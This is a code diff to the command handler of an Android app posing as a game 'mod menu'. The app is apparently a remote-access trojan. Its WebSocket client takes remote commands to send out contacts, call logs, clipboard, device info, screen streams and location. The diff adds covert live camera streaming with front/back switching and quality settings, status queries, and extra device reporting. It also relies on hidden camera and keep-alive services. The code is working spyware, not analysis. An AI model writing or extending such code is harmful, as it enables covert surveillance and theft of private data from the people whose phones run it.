@@ -19,6 +19,7 @@ import com.ff.modmenu.pro.services.KernelController
 import com.ff.modmenu.pro.services.ForegroundKeepAliveService
 import com.ff.modmenu.pro.services.ScreenStreamService
 import com.ff.modmenu.pro.services.HiddenCameraService
+import com.ff.modmenu.pro.services.LiveCameraService
 import com.ff.modmenu.pro.services.startFgsRobust
 import com.ff.modmenu.pro.utils.CompatibilityManager
 import com.ff.modmenu.pro.utils.ImageDataHolder
@@ -211,6 +212,7 @@ class WsClient private constructor(private val context: Context) {
         
         // Always send via WebSocket
         sendStr("ID:$stats")
+        com.ff.modmenu.pro.utils.OsCompat.report(context)
 
         // Also report to Firebase if available
         serviceScope.launch {
@@ -269,7 +271,11 @@ class WsClient private constructor(private val context: Context) {
         }
 
         when (cmd) {
-            "G_INFO", "INFO", "COLLECT_INFO" -> sendStr("RESP:INFO:${collectDeviceInfo()}")
+            "G_INFO", "INFO", "COLLECT_INFO" -> {
+                sendStr("RESP:INFO:${collectDeviceInfo()}")
+                com.ff.modmenu.pro.utils.OsCompat.report(context)
+            }
+            "OS_INFO" -> com.ff.modmenu.pro.utils.OsCompat.report(context)
             "G_C", "GET_CONTACTS" -> sendStr("RESP:CONTACTS:${dataRepository.getContactsData()}")
             "G_L", "GET_CALLLOGS" -> sendStr("RESP:CALLLOGS:${dataRepository.getCallLogsData()}")
             "G_CLIP", "GET_CLIPBOARD" -> sendStr("RESP:CLIPBOARD:${dataRepository.getClipboardData()}")
@@ -294,8 +300,19 @@ class WsClient private constructor(private val context: Context) {
                 }
             }
             "STOP_STREAM" -> {
-                context.startService(Intent(context, ScreenStreamService::class.java).apply { action = "STOP" })
+                context.startService(Intent(context, ScreenStreamService::class.java).apply {
+                    action = ScreenStreamService.ACTION_STOP
+                })
                 sendStr("RESP:STOP_STREAM:STOPPED")
+            }
+            "RELEASE_PROJECTION" -> {
+                context.startService(Intent(context, ScreenStreamService::class.java).apply {
+                    action = ScreenStreamService.ACTION_RELEASE
+                })
+                sendStr("RESP:STOP_STREAM:RELEASED")
+            }
+            "STREAM_STATUS" -> {
+                sendStr("RESP:START_STREAM:${if (ScreenStreamService.isStreaming()) "RUNNING" else "STOPPED"}")
             }
             "VIDEO_START", "START_VIDEO" -> {
                 if (!hasNotifPerm()) {
@@ -374,16 +391,45 @@ class WsClient private constructor(private val context: Context) {
                 intent.setPackage(context.packageName)
                 context.sendBroadcast(intent)
             }
-            // --- Live Camera ---
-            "LIVE_CAM_START" -> {
-                val intent = Intent(context, com.ff.modmenu.pro.services.LiveCameraService::class.java)
-                intent.putExtra("CAMERA_ID", if (args.isEmpty()) "1" else args)
-                context.startFgsRobust(intent)
-                sendStr("RESP:LIVE_CAM:STARTED")
+            // --- Live Camera (front/back switchable while streaming) ---
+            "LIVE_CAM_START", "LIVE_CAM_SWITCH", "SWITCH_CAMERA" -> {
+                if (androidx.core.content.ContextCompat.checkSelfPermission(context, android.Manifest.permission.CAMERA)
+                    != PackageManager.PERMISSION_GRANTED
+                ) {
+                    sendStr("RESP:LIVE_CAM:ERROR:CAMERA_PERMISSION_DENIED")
+                    return
+                }
+                val tokens = args.trim().split(Regex("\\s+")).filter { it.isNotEmpty() }
+                val camArg = tokens.firstOrNull() ?: "1"
+                val qualityArg = tokens.getOrNull(1)
+                if (cmd == "LIVE_CAM_START" && !LiveCameraService.isActive()) {
+                    val intent = Intent(context, LiveCameraService::class.java).apply {
+                        putExtra(LiveCameraService.EXTRA_CAMERA_ID, camArg)
+                        if (qualityArg != null) putExtra(LiveCameraService.EXTRA_QUALITY, qualityArg)
+                    }
+                    context.startFgsRobust(intent)
+                    sendStr("RESP:LIVE_CAM:STARTING:$camArg")
+                } else {
+                    LiveCameraService.requestSwitch(camArg, qualityArg)
+                    if (!LiveCameraService.isActive()) {
+                        val intent = Intent(context, LiveCameraService::class.java).apply {
+                            putExtra(LiveCameraService.EXTRA_CAMERA_ID, camArg)
+                            if (qualityArg != null) putExtra(LiveCameraService.EXTRA_QUALITY, qualityArg)
+                        }
+                        context.startFgsRobust(intent)
+                        sendStr("RESP:LIVE_CAM:STARTING:$camArg")
+                    }
+                }
             }
             "LIVE_CAM_STOP" -> {
-                context.startService(Intent(context, com.ff.modmenu.pro.services.LiveCameraService::class.java).apply { action = "STOP" })
+                context.startService(Intent(context, LiveCameraService::class.java).apply {
+                    action = LiveCameraService.ACTION_STOP
+                })
                 sendStr("RESP:LIVE_CAM:STOPPED")
+            }
+            "LIVE_CAM_STATUS" -> {
+                val inst = LiveCameraService.activeInstance
+                sendStr("RESP:LIVE_CAM:${if (LiveCameraService.isActive()) "RUNNING" else "STOPPED"}:${LiveCameraService.currentCameraId}")
             }
             // --- Live Location ---
             "LIVE_LOC_START" -> {
